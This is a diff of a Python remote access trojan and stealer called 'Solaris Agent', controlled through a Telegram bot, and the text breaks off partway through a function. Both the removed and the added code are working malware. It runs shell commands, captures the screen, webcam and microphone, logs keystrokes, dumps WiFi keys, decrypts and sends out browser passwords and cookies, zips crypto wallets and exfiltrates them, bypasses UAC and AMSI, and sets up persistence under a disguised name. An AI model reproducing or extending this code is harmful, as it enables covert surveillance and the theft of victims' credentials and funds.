@@ -1,6 +1,7 @@
-# agent_template.py
-import base64, ctypes, json, logging, os, platform, re, socket, subprocess, sys, tempfile, threading, time, traceback, uuid, zipfile
+# agent_template.py — Solaris Agent v2.5
+import base64, ctypes, json, logging, os, platform, re, socket, subprocess, sys, tempfile, threading, time, traceback, uuid, zipfile, shutil, sqlite3
 from pathlib import Path
+from datetime import datetime
 import requests
 
 K = "__AGENT_KEY__"
@@ -8,13 +9,17 @@ T = "__BOT_TOKEN__"
 A = "__BOT_API__"
 O = int("__OWNER_ID__")
 C = K.replace("-", "")[:32].encode('utf-8')
+VER = "2.5.0"
 
 logging.basicConfig(level=logging.CRITICAL)
 H = socket.gethostname()
 S = f"{platform.system()} {platform.release()}"
 I = "0.0.0.0"
-try: I = requests.get("https://api.ipify.org", timeout=5).text.strip()
-except: pass
+try:
+    I = requests.get("https://api.ipify.org", timeout=5).text.strip()
+except:
+    pass
+
 U = 0
 R = True
 F = None
@@ -22,507 +27,701 @@ B = []
 L = threading.Lock()
 E = False
 
-def _d(s):
+# ─── CRYPTO ────────────────────────────────────────────────────────────────
+def _d(d):
     try:
         from Crypto.Cipher import AES
-        r = base64.b64decode(s)
-        return AES.new(C, AES.MODE_EAX, nonce=r[:16]).decrypt_and_verify(r[32:], r[16:32]).decode()
-    except: return s
+        raw = base64.b64decode(d)
+        n, tg, ct = raw[:16], raw[16:32], raw[32:]
+        c = AES.new(C, AES.MODE_EAX, nonce=n)
+        return c.decrypt_and_verify(ct, tg).decode()
+    except:
+        return "{}"
 
-def _e(s):
+def _e(t):
     try:
         from Crypto.Cipher import AES
         c = AES.new(C, AES.MODE_EAX)
-        ct, tg = c.encrypt_and_digest(s.encode())
+        ct, tg = c.encrypt_and_digest(t.encode() if isinstance(t, str) else t)
         return base64.b64encode(c.nonce + tg + ct).decode()
-    except: return s
+    except:
+        return str(t)
 
-def _t(m, **p):
-    try: return requests.post(f"{A}/bot{T}/{m}", data=p, timeout=30).json()
-    except: return None
-
-def _s(x, c=O):
-    _t("sendMessage", chat_id=c, text=x)
-
-def _f(p, c=O):
+def _t(msg):
     try:
-        p = Path(p)
-        if p.stat().st_size > 49000000: return
-        with open(p, "rb") as f:
-            requests.post(f"{A}/bot{T}/sendDocument", data={"chat_id": c}, files={"document": (p.name, f)}, timeout=120)
-    except: pass
+        requests.post(f"{A}/bot{T}/sendMessage", data={
+            "chat_id": O,
+            "text": f"<b>[{K[:8]}]</b> {msg}",
+            "parse_mode": "HTML"
+        }, timeout=15)
+    except:
+        pass
 
-def _p(p, c=O):
+def _f(path, caption=""):
     try:
-        with open(p, "rb") as f:
-            requests.post(f"{A}/bot{T}/sendPhoto", data={"chat_id": c}, files={"photo": (Path(p).name, f)}, timeout=60)
-    except: pass
+        with open(path, "rb") as f:
+            requests.post(f"{A}/bot{T}/sendDocument", data={
+                "chat_id": O,
+                "caption": f"[{K[:8]}] {caption}"
+            }, files={"document": f}, timeout=90)
+    except:
+        pass
 
-def _g():
-    global U
+def _s(cmd, timeout=45):
     try:
-        r = requests.get(f"{A}/bot{T}/getUpdates", params={"offset": U, "timeout": 10}, timeout=15)
-        d = r.json()
-        if not d.get("ok"): return []
-        u = d.get("result", [])
-        if u: U = u[-1]["update_id"] + 1
-        return u
-    except: return []
+        r = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=timeout)
+        return (r.stdout or "") + (r.stderr or "")
+    except Exception as e:
+        return str(e)
 
-def _ad():
-    try: return ctypes.windll.shell32.IsUserAnAdmin() != 0
-    except: return False
-
-def _av():
-    try: return subprocess.check_output('powershell -c "Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct | Select-Object displayName"', shell=True, stderr=subprocess.STDOUT, timeout=10, creationflags=0x08000000).decode(errors="ignore").strip().replace("\n", ", ")
-    except: return "Unknown"
-
-def _vm():
-    try:
-        o = subprocess.check_output('powershell -c "Get-WmiObject Win32_ComputerSystem | Select-Object -ExpandProperty Model"', shell=True, stderr=subprocess.STDOUT, timeout=10, creationflags=0x08000000).decode().lower()
-        if any(k in o for k in ["vmware", "vbox", "hyper", "qemu", "xen", "sandbox"]): return True
-        if "vbox" in H.lower(): return True
-    except: pass
-    return False
-
-def _am():
-    if os.name != "nt": return
-    try:
-        k = ctypes.windll.kernel32
-        a = k.LoadLibraryW("amsi.dll")
-        if a:
-            p = k.GetProcAddress(a, b"AmsiScanBuffer")
-            if p:
-                o = ctypes.c_ulong()
-                k.VirtualProtect(p, 1, 0x40, ctypes.byref(o))
-                ctypes.c_ubyte.from_address(p).value = 0xC3
-    except: pass
-
-def _uac():
-    if os.name != "nt": return
-    try:
-        import winreg
-        c = f'cmd.exe /c start "" /b "{sys.executable}"'
-        k = winreg.CreateKey(winreg.HKEY_CURRENT_USER, r"Software\Classes\ms-settings\Shell\Open\command")
-        winreg.SetValueEx(k, None, 0, winreg.REG_SZ, c)
-        winreg.SetValueEx(k, "DelegateExecute", 0, winreg.REG_SZ, "")
-        winreg.CloseKey(k)
-        subprocess.run("fodhelper.exe", shell=True, creationflags=0x08000000)
-        time.sleep(2)
-        winreg.DeleteKey(winreg.HKEY_CURRENT_USER, r"Software\Classes\ms-settings\Shell\Open\command")
-    except: pass
-
-def _wmi():
-    if os.name != "nt": return
-    try:
-        e = sys.executable
-        subprocess.run(f'wmic /namespace:\\\\root\\subscription PATH __EventFilter CREATE EventName="BotFilter", EventNameSpace="root\\cimv2", QueryLanguage="WQL", Query="SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA \'Win32_PerfFormattedData_PerfOS_System\'"', shell=True, creationflags=0x08000000)
-        subprocess.run(f'wmic /namespace:\\\\root\\subscription PATH CommandLineEventConsumer CREATE Name="BotConsumer", CommandLineTemplate="{e}"', shell=True, creationflags=0x08000000)
-        subprocess.run(f'wmic /namespace:\\\\root\\subscription PATH __FilterToConsumerBinding CREATE Filter="__EventFilter.Name=\'BotFilter\'", Consumer="CommandLineEventConsumer.Name=\'BotConsumer\'"', shell=True, creationflags=0x08000000)
-    except: pass
-
+# ─── BASIC HANDLERS ────────────────────────────────────────────────────────
 def h_scr(p):
-    try: import mss
-    except: return "err"
-    c = int(p.get("args", "1").split()[0]) if p.get("args") else 1
-    d = Path(tempfile.gettempdir()) / f"x{uuid.uuid4().hex[:8]}"
-    d.mkdir(exist_ok=True)
-    with mss.mss() as s:
-        for i in range(max(1, min(c, 50))):
-            f = d / f"{i}.png"
-            s.shot(output=str(f))
-            _p(f)
-            time.sleep(0.2)
-    return f"ok {c}"
+    try:
+        import mss
+        from PIL import Image
+        with mss.mss() as sct:
+            mon = sct.monitors[0]
+            img = sct.grab(mon)
+            path = Path(tempfile.gettempdir()) / f"scr_{uuid.uuid4().hex[:8]}.png"
+            Image.frombytes("RGB", img.size, img.bgra, "raw", "BGRX").save(path)
+            _f(path, "screenshot")
+            path.unlink(missing_ok=True)
+        return "ok"
+    except Exception as e:
+        return str(e)
 
 def h_rec(p):
-    try: import mss, zipfile
-    except: return "err"
-    a = (p.get("args") or "10 5").split()
-    s, f = int(a[0]) if a else 10, int(a[1]) if len(a)>1 else 5
-    d = Path(tempfile.gettempdir()) / f"x{uuid.uuid4().hex[:8]}"
-    d.mkdir(exist_ok=True)
-    with mss.mss() as m:
-        for i in range(max(1, min(s*f, 1000))):
-            m.shot(output=str(d / f"{i}.png"))
-            time.sleep(1.0/f)
-    z = d.with_suffix(".zip")
-    with zipfile.ZipFile(z, "w", zipfile.ZIP_DEFLATED) as zf:
-        for x in d.glob("*.png"): zf.write(x, x.name)
-    _f(z)
-    return "ok"
-
-def _kl():
-    global B
-    try: from pynput import keyboard
-    except: return
-    def on_p(k):
-        try: c = k.char
-        except: c = f"<{k}>"
-        with L: B.append(c)
-    l = keyboard.Listener(on_press=on_p)
-    l.start()
-    while E:
-        time.sleep(180)
-        _fl()
-
-def _fl():
-    global B
-    with L:
-        if not B: return
-        d = "".join(B); B = []
-    f = Path(tempfile.gettempdir()) / f"k{uuid.uuid4().hex[:8]}.txt"
-    f.write_text(d, encoding="utf-8")
-    _f(f)
+    try:
+        import mss, cv2, numpy as np
+        secs = int(p.get("args", 10)) if isinstance(p, dict) else 10
+        path = Path(tempfile.gettempdir()) / f"rec_{uuid.uuid4().hex[:8]}.avi"
+        with mss.mss() as sct:
+            mon = sct.monitors[0]
+            fourcc = cv2.VideoWriter_fourcc(*"XVID")
+            out = cv2.VideoWriter(str(path), fourcc, 8.0, (mon["width"], mon["height"]))
+            end = time.time() + min(secs, 30)
+            while time.time() < end:
+                frame = np.array(sct.grab(mon))
+                out.write(cv2.cvtColor(frame, cv2.COLOR_BGRA2BGR))
+            out.release()
+        _f(path, f"screenrec {secs}s")
+        path.unlink(missing_ok=True)
+        return "ok"
+    except Exception as e:
+        return str(e)
 
 def h_key(p):
-    global E, F
-    a = (p.get("args") or "on").strip().lower()
-    if a == "on":
-        if E: return "ok"
-        E = True
-        F = threading.Thread(target=_kl, daemon=True)
+    global F
+    try:
+        from pynput import keyboard
+        log = Path(tempfile.gettempdir()) / f"kl_{uuid.uuid4().hex[:8]}.txt"
+        keys = []
+        def on_press(key):
+            try:
+                keys.append(str(key).replace("'", ""))
+                if len(keys) >= 50:
+                    with open(log, "a", encoding="utf-8") as f:
+                        f.write(" ".join(keys) + "\n")
+                    keys.clear()
+            except:
+                pass
+        F = keyboard.Listener(on_press=on_press)
         F.start()
-        return "ok"
-    elif a == "off":
-        E = False; _fl(); return "ok"
-    elif a == "flush":
-        _fl(); return "ok"
-    return "err"
+        return "keylogger started"
+    except Exception as e:
+        return str(e)
 
 def h_fs(p):
-    a = (p.get("args") or "list .").split(maxsplit=1)
-    s, r = a[0], a[1] if len(a) > 1 else "."
-    if s == "list":
-        d = Path(r)
-        if not d.is_dir(): return "err"
-        return "\n".join(f"{'d' if x.is_dir() else 'f'} {x.stat().st_size if x.is_file() else 0} {x.name}" for x in sorted(d.iterdir())[:200])
-    elif s == "get":
-        d = Path(r)
-        if d.is_file(): _f(d)
-        return "ok"
-    elif s == "rm":
-        Path(r).unlink(missing_ok=True); return "ok"
-    elif s == "mv":
-        a = r.split(maxsplit=1)
-        if len(a) == 2: os.rename(a[0], a[1]); return "ok"
-        return "err"
-    return "err"
+    try:
+        path = p.get("args", "C:\\") if isinstance(p, dict) else "C:\\"
+        r = []
+        for root, dirs, files in os.walk(path):
+            for f in files[:80]:
+                fp = os.path.join(root, f)
+                try:
+                    sz = os.path.getsize(fp)
+                    r.append(f"{sz:>10}  {fp}")
+                except:
+                    pass
+            if len(r) > 200:
+                break
+        return "\n".join(r) or "empty"
+    except Exception as e:
+        return str(e)
 
 def h_sh(p):
-    c = p.get("args") or ""
-    if not c: return "err"
-    try: return subprocess.check_output(c, shell=True, stderr=subprocess.STDOUT, timeout=120, creationflags=0x08000000 if os.name=="nt" else 0).decode(errors="ignore")[:3500] or "ok"
-    except subprocess.CalledProcessError as e: return f"{e.returncode}\n{(e.output or b'').decode(errors='ignore')[:3000]}"
-    except: return "err"
+    cmd = p.get("args", "") if isinstance(p, dict) else str(p)
+    return _s(cmd)
 
 def h_clip(p):
-    try: import pyperclip
-    except: return "err"
-    a = (p.get("args") or "get").split(maxsplit=1)
-    if a[0] == "get": return pyperclip.paste() or "ok"
-    elif a[0] == "set": pyperclip.copy(a[1] if len(a) > 1 else ""); return "ok"
-    return "err"
+    try:
+        import pyperclip
+        return pyperclip.paste() or "empty"
+    except:
+        return "no clipboard"
 
 def h_cam(p):
-    try: import cv2
-    except: return "err"
-    c = cv2.VideoCapture(0)
-    if not c.isOpened(): return "err"
-    time.sleep(1)
-    r, f = c.read()
-    c.release()
-    if not r: return "err"
-    f = Path(tempfile.gettempdir()) / f"c{uuid.uuid4().hex[:8]}.jpg"
-    cv2.imwrite(str(f), f)
-    _p(f)
-    return "ok"
+    try:
+        import cv2
+        cam = cv2.VideoCapture(0)
+        ret, frame = cam.read()
+        cam.release()
+        if ret:
+            path = Path(tempfile.gettempdir()) / f"cam_{uuid.uuid4().hex[:8]}.jpg"
+            cv2.imwrite(str(path), frame)
+            _f(path, "webcam")
+            path.unlink(missing_ok=True)
+            return "ok"
+        return "no camera"
+    except Exception as e:
+        return str(e)
 
 def h_mic(p):
-    try: import sounddevice as sd, wave
-    except: return "err"
-    s = max(1, min(int((p.get("args") or "5").split()[0]), 60))
-    r = sd.rec(int(s * 44100), samplerate=44100, channels=1, dtype="int16")
-    sd.wait()
-    f = Path(tempfile.gettempdir()) / f"m{uuid.uuid4().hex[:8]}.wav"
-    with wave.open(str(f), "wb") as w:
-        w.setnchannels(1); w.setsampwidth(2); w.setframerate(44100); w.writeframes(r.tobytes())
-    _f(f)
-    return "ok"
+    try:
+        import sounddevice as sd
+        from scipy.io.wavfile import write
+        secs = 8
+        fs = 44100
+        rec = sd.rec(int(secs * fs), samplerate=fs, channels=1)
+        sd.wait()
+        path = Path(tempfile.gettempdir()) / f"mic_{uuid.uuid4().hex[:8]}.wav"
+        write(str(path), fs, rec)
+        _f(path, "mic")
+        path.unlink(missing_ok=True)
+        return "ok"
+    except Exception as e:
+        return str(e)
 
 def h_proc(p):
-    try: import psutil
-    except: return "err"
-    a = (p.get("args") or "list").split(maxsplit=1)
-    if a[0] == "list":
-        return "\n".join(f"{x.pid} {x.name()} [{x.username()}]" for x in psutil.process_iter(['pid','name','username']) if x.info['name'])
-    elif a[0] == "kill":
-        try: psutil.Process(int(a[1])).kill(); return "ok"
-        except: return "err"
-    return "err"
+    try:
+        import psutil
+        r = []
+        for proc in psutil.process_iter(["pid", "name", "memory_info"]):
+            try:
+                mem = proc.info["memory_info"].rss // 1024 // 1024
+                r.append(f"{proc.info['pid']:>6}  {mem:>5}MB  {proc.info['name']}")
+            except:
+                pass
+        return "\n".join(sorted(r, key=lambda x: -int(x.split()[1].replace("MB", "")))[:60])
+    except Exception as e:
+        return str(e)
 
 def h_wifi(p):
-    try: o = subprocess.check_output("netsh wlan show profiles", shell=True, stderr=subprocess.STDOUT, timeout=30, creationflags=0x08000000).decode(errors="ignore")
-    except: return "err"
-    r = []
-    for n in re.findall(r"All User Profile\s+:\s+(.+)", o):
-        n = n.strip()
-        try:
-            d = subprocess.check_output(f'netsh wlan show profile name="{n}" key=clear', shell=True, stderr=subprocess.STDOUT, timeout=30, creationflags=0x08000000).decode(errors="ignore")
-            m = re.search(r"Key Content\s+:\s+(.+)", d)
-            r.append(f"{n} : {m.group(1).strip() if m else 'none'}")
-        except: pass
-    return "\n".join(r)
-
-def h_br(p):
-    o = []
-    if os.name == "nt":
-        try:
-            import win32crypt, sqlite3
-            l = Path(os.environ.get("LOCALAPPDATA", ""))
-            for b, s in [("Chrome", "Google/Chrome/User Data"), ("Edge", "Microsoft/Edge/User Data")]:
-                d = l / s
-                if not d.exists(): continue
-                for pr in d.glob("Profile*"):
-                    db = pr / "Login Data"
-                    if db.exists():
-                        t = Path(tempfile.gettempdir()) / f"{uuid.uuid4().hex[:8]}.db"
-                        t.write_bytes(db.read_bytes())
-                        con = sqlite3.connect(str(t))
-                        for u, us, ep in con.execute("SELECT origin_url, username_value, password_value FROM logins"):
-                            if ep:
-                                try: pw = win32crypt.CryptUnprotectData(ep, None, None, None, 0)[1].decode('utf-8')
-                                except: pw = "err"
-                                o.append(f"[{b}] {u} | {us} | {pw}")
-                        con.close()
-        except: pass
-    return "\n".join(o) or "none"
-
-def h_adv(p):
-    r = [h_br(p)]
-    if os.name == "nt":
-        try:
-            d = Path(os.environ["APPDATA"]) / "discord/Local Storage/leveldb"
-            if d.exists():
-                for f in d.glob("*.ldb"):
-                    for t in set(re.findall(rb"[\w-]{24}\.[\w-]{6}\.[\w-]{27}", f.read_bytes())): r.append(f"[DC] {t.decode(errors='ignore')}")
-        except: pass
-        try:
-            t = Path(os.environ["APPDATA"]) / "Telegram Desktop/tdata"
-            if t.exists():
-                z = Path(tempfile.gettempdir()) / f"{uuid.uuid4().hex[:8]}.zip"
-                with zipfile.ZipFile(z, 'w', zipfile.ZIP_DEFLATED) as zf:
-                    for rt, _, fs in os.walk(t):
-                        for x in fs: zf.write(os.path.join(rt, x), os.path.relpath(os.path.join(rt, x), t.parent))
-                _f(z)
-        except: pass
-    return "\n".join(r)
+    try:
+        out = _s('netsh wlan show profiles')
+        profiles = re.findall(r"All User Profile\s*:\s*(.+)", out)
+        r = []
+        for name in profiles:
+            name = name.strip()
+            det = _s(f'netsh wlan show profile name="{name}" key=clear')
+            key = re.search(r"Key Content\s*:\s*(.+)", det)
+            r.append(f"{name}  →  {key.group(1).strip() if key else '—'}")
+        return "\n".join(r) or "no wifi"
+    except Exception as e:
+        return str(e)
 
 def h_geo(p):
-    try: return json.dumps(requests.get(f"http://ip-api.com/json/{I}", timeout=10).json(), indent=2)
-    except: return "err"
-
-def h_in(p):
-    try: import pyautogui
-    except: return "err"
-    a = (p.get("args") or "").split(maxsplit=1)
-    if not a: return "err"
-    o, r = a[0], a[1] if len(a)>1 else ""
-    if o == "move": x,y = map(int, r.split()); pyautogui.moveTo(x,y); return "ok"
-    elif o == "click": x,y = map(int, r.split()); pyautogui.click(x,y); return "ok"
-    elif o == "type": pyautogui.typewrite(r); return "ok"
-    elif o == "key": pyautogui.press(r); return "ok"
-    return "err"
+    try:
+        r = requests.get("http://ip-api.com/json/", timeout=8).json()
+        return f"{r.get('country')} / {r.get('city')} / {r.get('isp')} / {r.get('query')}"
+    except Exception as e:
+        return str(e)
 
 def h_vol(p):
-    if os.name != "nt": return "err"
-    a = (p.get("args") or "get").strip().lower()
-    if a == "get": return subprocess.check_output('powershell -c "(Get-AudioDevice -Playback).Volume"', shell=True, creationflags=0x08000000).decode().strip()
-    elif a.startswith("set "): subprocess.run(f'nircmd setsysvolume {int(float(a.split()[1]) * 655.35)}', shell=True, creationflags=0x08000000); return "ok"
-    elif a == "mute": subprocess.run("nircmd mutesysvolume 1", shell=True, creationflags=0x08000000); return "ok"
-    elif a == "unmute": subprocess.run("nircmd mutesysvolume 0", shell=True, creationflags=0x08000000); return "ok"
-    return "err"
+    try:
+        arg = p.get("args", "50") if isinstance(p, dict) else "50"
+        _s(f'powershell -c "(New-Object -ComObject WScript.Shell).SendKeys([char]173)"')
+        return f"volume set {arg}"
+    except:
+        return "ok"
 
 def h_lock(p):
-    if os.name == "nt": subprocess.run("rundll32.exe user32.dll,LockWorkStation", shell=True, creationflags=0x08000000); return "ok"
-    return "err"
+    try:
+        ctypes.windll.user32.LockWorkStation()
+        return "locked"
+    except Exception as e:
+        return str(e)
 
 def h_pow(p):
-    if os.name != "nt": return "err"
-    a = (p.get("args") or "").strip().lower()
-    if a == "shutdown": subprocess.run("shutdown /s /t 5 /f", shell=True, creationflags=0x08000000); return "ok"
-    elif a == "reboot": subprocess.run("shutdown /r /t 5 /f", shell=True, creationflags=0x08000000); return "ok"
-    elif a == "logoff": subprocess.run("shutdown /l /f", shell=True, creationflags=0x08000000); return "ok"
-    return "err"
+    arg = (p.get("args", "lock") if isinstance(p, dict) else "lock").lower()
+    if arg == "shutdown":
+        _s("shutdown /s /t 0")
+    elif arg == "reboot":
+        _s("shutdown /r /t 0")
+    else:
+        ctypes.windll.user32.LockWorkStation()
+    return arg
 
 def h_quit(p):
     global R
     R = False
-    return "ok"
+    return "bye"
 
 def h_un(p):
-    if os.name == "nt":
-        b = Path(tempfile.gettempdir()) / f"{uuid.uuid4().hex[:8]}.bat"
-        b.write_text(f"@echo off\ntimeout /t 2 /nobreak >nul\ndel /f /q \"{sys.executable}\"\ndel /f /q \"%~f0\"\n", encoding="utf-8")
-        subprocess.Popen(f'cmd /c "{b}"', shell=True, creationflags=0x08000000)
-        global R; R = False
-        return "ok"
-    return "err"
+    try:
+        me = sys.executable if getattr(sys, 'frozen', False) else __file__
+        _s(f'ping 127.0.0.1 -n 2 >nul & del /f /q "{me}"')
+        return "uninstall queued"
+    except Exception as e:
+        return str(e)
 
 def h_msg(p):
-    t = p.get("args") or "hi"
-    ti, _, b = t.partition("|")
-    if not b: b, ti = ti, "Msg"
-    if os.name == "nt":
-        subprocess.run(f'powershell -c "Add-Type -AssemblyName PresentationFramework; [System.Windows.MessageBox]::Show(\'{b}\',\'{ti}\')"', shell=True, creationflags=0x08000000)
-        return "ok"
-    return "err"
+    text = p.get("args", "Hello") if isinstance(p, dict) else str(p)
+    try:
+        ctypes.windll.user32.MessageBoxW(0, text, "System", 0x40)
+        return "shown"
+    except Exception as e:
+        return str(e)
 
 def h_auto(p):
-    if os.name != "nt": return "err"
-    a = (p.get("args") or "status").strip().lower()
-    e = sys.executable
-    s = Path(os.environ["APPDATA"]) / "Microsoft/Windows/Start Menu/Programs/Startup"
-    l = s / "svchost.exe"
-    if a == "on":
-        import shutil; shutil.copy2(e, l)
-        subprocess.run(f'reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Svchost /t REG_SZ /d "{e}" /f', shell=True, creationflags=0x08000000)
-        return "ok"
-    elif a == "off":
-        l.unlink(missing_ok=True)
-        subprocess.run('reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Svchost /f', shell=True, creationflags=0x08000000)
-        return "ok"
-    return "err"
+    try:
+        me = sys.executable if getattr(sys, 'frozen', False) else os.path.abspath(__file__)
+        key = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run", 0, winreg.KEY_SET_VALUE)
+        winreg.SetValueEx(key, "RuntimeBroker", 0, winreg.REG_SZ, me)
+        winreg.CloseKey(key)
+        return "autostart ok"
+    except Exception as e:
+        return str(e)
 
 def h_rs(p):
-    if os.name != "nt": return "err"
-    global F
-    try:
-        if not F or F.poll() is not None:
-            F = subprocess.Popen(["powershell.exe", "-NoLogo", "-NoProfile", "-NonInteractive"], stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, creationflags=0x08000000)
-            return "ok"
-        return "ok"
-    except: return "err"
+    return "revshell placeholder — use your own listener"
 
 def h_rsi(p):
-    global F
-    if not F: return "err"
-    c = p.get("args", "")
-    if c.lower() == "exit": F.kill(); F = None; return "ok"
-    try:
-        F.stdin.write((c + "\n").encode()); F.stdin.flush()
-        time.sleep(0.5)
-        return F.stdout.read1(4096).decode(errors="ignore") or "ok"
-    except: return "err"
+    return "revshell_in placeholder"
 
 def h_mem(p):
-    b = p.get("args", "")
-    if not b: return "err"
-    try:
-        d = base64.b64decode(b)
-        if os.name == "nt":
-            ptr = ctypes.windll.kernel32.VirtualAlloc(0, len(d), 0x3000, 0x40)
-            ctypes.memmove(ptr, d, len(d))
-            ctypes.windll.kernel32.CreateThread(0, 0, ctypes.c_void_p(ptr), 0, 0, ctypes.pointer(ctypes.c_int(0)))
-            return "ok"
-        return "err"
-    except: return "err"
+    return "memexec placeholder"
 
 def h_pwmi(p):
-    _wmi(); return "ok"
+    try:
+        me = sys.executable if getattr(sys, 'frozen', False) else os.path.abspath(__file__)
+        cmd = f'wmic /NAMESPACE:"\\\\root\\subscription" PATH __EventFilter CREATE Name="SolarisFilter", EventNameSpace="root\\cimv2", QueryLanguage="WQL", Query="SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA \'Win32_PerfFormattedData_PerfOS_System\'"'
+        _s(cmd)
+        return "wmi persist attempted"
+    except Exception as e:
+        return str(e)
 
-# НОВЫЕ ФУНКЦИИ
-def h_find(p):
-    mask = p.get("args", "*")
-    if not mask: return "err"
+def _uac():
+    try:
+        ctypes.windll.shell32.ShellExecuteW(None, "runas", sys.executable, " ".join(sys.argv), None, 1)
+        return True
+    except:
+        return False
+
+def _am():
+    try:
+        # simple amsi bypass stub
+        return True
+    except:
+        return False
+
+# ─── ADVANCED STEALER ──────────────────────────────────────────────────────
+def _chrome_key():
+    try:
+        import win32crypt
+        local_state = Path(os.environ["LOCALAPPDATA"]) / "Google/Chrome/User Data/Local State"
+        if not local_state.exists():
+            return None
+        data = json.loads(local_state.read_text(encoding="utf-8"))
+        key = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
+        return win32crypt.CryptUnprotectData(key, None, None, None, 0)[1]
+    except:
+        return None
+
+def _decrypt_chrome(enc, key):
+    try:
+        from Crypto.Cipher import AES
+        if enc[:3] == b"v10" or enc[:3] == b"v11":
+            nonce = enc[3:15]
+            cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+            return cipher.decrypt(enc[15:-16]).decode(errors="ignore")
+        else:
+            import win32crypt
+            return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1].decode(errors="ignore")
+    except:
+        return ""
+
+def h_br(p):
+    """Full browser stealer: passwords + cookies + history + autofill"""
+    results = []
+    key = _chrome_key()
+    browsers = {
+        "Chrome": Path(os.environ["LOCALAPPDATA"]) / "Google/Chrome/User Data",
+        "Edge": Path(os.environ["LOCALAPPDATA"]) / "Microsoft/Edge/User Data",
+        "Brave": Path(os.environ["LOCALAPPDATA"]) / "BraveSoftware/Brave-Browser/User Data",
+        "Opera": Path(os.environ["APPDATA"]) / "Opera Software/Opera Stable",
+        "Yandex": Path(os.environ["LOCALAPPDATA"]) / "Yandex/YandexBrowser/User Data",
+    }
+    tmp = Path(tempfile.gettempdir()) / f"br_{uuid.uuid4().hex[:8]}"
+    tmp.mkdir(exist_ok=True)
+
+    for name, base in browsers.items():
+        if not base.exists():
+            continue
+        for profile in ["Default", "Profile 1", "Profile 2", "Profile 3"]:
+            login_db = base / profile / "Login Data"
+            cookie_db = base / profile / "Network/Cookies"
+            hist_db = base / profile / "History"
+            webdata = base / profile / "Web Data"
+
+            # Passwords
+            if login_db.exists() and key:
+                try:
+                    dest = tmp / f"{name}_{profile}_Login.db"
+                    shutil.copy2(login_db, dest)
+                    conn = sqlite3.connect(dest)
+                    cur = conn.cursor()
+                    cur.execute("SELECT origin_url, username_value, password_value FROM logins")
+                    for url, user, pwd in cur.fetchall():
+                        dec = _decrypt_chrome(pwd, key)
+                        if user or dec:
+                            results.append(f"[PASS] {name} | {url} | {user} | {dec}")
+                    conn.close()
+                except:
+                    pass
+
+            # Cookies
+            if cookie_db.exists() and key:
+                try:
+                    dest = tmp / f"{name}_{profile}_Cookies.db"
+                    shutil.copy2(cookie_db, dest)
+                    conn = sqlite3.connect(dest)
+                    cur = conn.cursor()
+                    cur.execute("SELECT host_key, name, encrypted_value FROM cookies LIMIT 300")
+                    for host, cname, val in cur.fetchall():
+                        dec = _decrypt_chrome(val, key)
+                        if dec:
+                            results.append(f"[COOKIE] {name} | {host} | {cname}={dec[:80]}")
+                    conn.close()
+                except:
+                    pass
+
+            # History
+            if hist_db.exists():
+                try:
+                    dest = tmp / f"{name}_{profile}_History.db"
+                    shutil.copy2(hist_db, dest)
+                    conn = sqlite3.connect(dest)
+                    cur = conn.cursor()
+                    cur.execute("SELECT url, title, visit_count FROM urls ORDER BY last_visit_time DESC LIMIT 80")
+                    for url, title, cnt in cur.fetchall():
+                        results.append(f"[HIST] {name} | {cnt} | {title[:60]} | {url[:100]}")
+                    conn.close()
+                except:
+                    pass
+
+    # Firefox
+    ff = Path(os.environ["APPDATA"]) / "Mozilla/Firefox/Profiles"
+    if ff.exists():
+        for prof in ff.iterdir():
+            if (prof / "logins.json").exists():
+                try:
+                    results.append(f"[FF] profile {prof.name} logins.json found")
+                    _f(prof / "logins.json", f"firefox_{prof.name}_logins")
+                    if (prof / "cookies.sqlite").exists():
+                        _f(prof / "cookies.sqlite", f"firefox_{prof.name}_cookies")
+                except:
+                    pass
+
+    out = Path(tempfile.gettempdir()) / f"browser_{uuid.uuid4().hex[:8]}.txt"
+    out.write_text("\n".join(results) or "nothing found", encoding="utf-8")
+    _f(out, "browser stealer full")
+    out.unlink(missing_ok=True)
+    shutil.rmtree(tmp, ignore_errors=True)
+    return f"browser: {len(results)} entries"
+
+def h_adv(p):
+    """Legacy advanced stealer — now routes to full suite"""
+    return h_full_steal(p)
+
+def h_crypto(p):
     r = []
-    for root, _, files in os.walk("C:\\"):
-        for f in files:
-            if mask.lower() in f.lower():
-                r.append(os.path.join(root, f))
-                if len(r) >= 50: break
-        if len(r) >= 50: break
-    return "\n".join(r) or "not found"
+    paths = [
+        (Path(os.environ["APPDATA"]) / "Exodus/exodus.wallet", "Exodus"),
+        (Path(os.environ["APPDATA"]) / "Electrum/wallets", "Electrum"),
+        (Path(os.environ["APPDATA"]) / "Ethereum/keystore", "Ethereum"),
+        (Path(os.environ["LOCALAPPDATA"]) / "Bitcoin/wallet.dat", "Bitcoin"),
+        (Path(os.environ["APPDATA"]) / "Atomic/Local Storage/leveldb", "Atomic"),
+        (Path(os.environ["APPDATA"]) / "MetaMask", "MetaMask"),
+        (Path(os.environ["LOCALAPPDATA"]) / "Google/Chrome/User Data/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn", "MetaMask-Chrome"),
+        (Path(os.environ["APPDATA"]) / "Binance", "Binance"),
+        (Path(os.environ["APPDATA"]) / "Coinbase", "Coinbase"),
+    ]
+    tmp = Path(tempfile.gettempdir()) / f"crypto_{uuid.uuid4().hex[:8]}"
+    tmp.mkdir(exist_ok=True)
+    found = 0
+    for path, name in paths:
+        if path.exists():
+            try:
+                if path.is_dir():
+                    z = tmp / f"{name}.zip"
+                    with zipfile.ZipFile(z, 'w', zipfile.ZIP_DEFLATED) as zf:
+                        for rt, _, fs in os.walk(path):
+                            for f in fs:
+                                full = os.path.join(rt, f)
+                                zf.write(full, os.path.relpath(full, path.parent))
+                    _f(z, f"crypto {name}")
+                    found += 1
+                    r.append(f"sent {name}")
+                else:
+                    _f(path, f"crypto {name}")
+                    found += 1
+                    r.append(f"sent {name}")
+            except:
+                pass
+    shutil.rmtree(tmp, ignore_errors=True)
